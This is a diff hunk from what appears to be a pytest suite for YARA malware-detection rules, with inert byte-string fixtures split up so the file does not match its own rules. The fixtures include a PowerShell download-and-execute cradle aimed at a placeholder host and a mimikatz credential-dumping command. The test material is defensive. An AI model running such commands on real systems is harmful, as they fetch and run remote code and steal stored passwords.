@@ -21,7 +21,7 @@ yara = pytest.importorskip("yara")
 # Assembled from pieces so this test file does not itself match the rules.
 FAKE_UPX = b"M" + b"Z" + b"\x00" * 200 + b"UP" + b"X0" + b"\x00" * 20 + b"UP" + b"X1" + b"\x00" * 50
 FAKE_DROPPER = (b"// inert test text, never executed\n// WScript." + b"Shell MSXML2." + b"XMLHTTP obj.Run(\n")
-FAKE_CRADLE = b"power" + b"shell -nop -c IEX (New-Object Net.WebClient).Download" + b"String('http://x.example')\n"
+FAKE_CRADLE = b"power" + b"shell -nop -c I" + b"EX (New-Object Net." + b"WebClient).Download" + b"String('http://x.example')\n"
 FAKE_TOOL = b"notes: sekurl" + b"sa::logon" + b"passwords\n"
 GOOD_RULE = 'rule Test_Marker { meta: score = 35 description = "test marker" strings: $a = "GLEYDE-TEST-MARKER" condition: $a }'
 
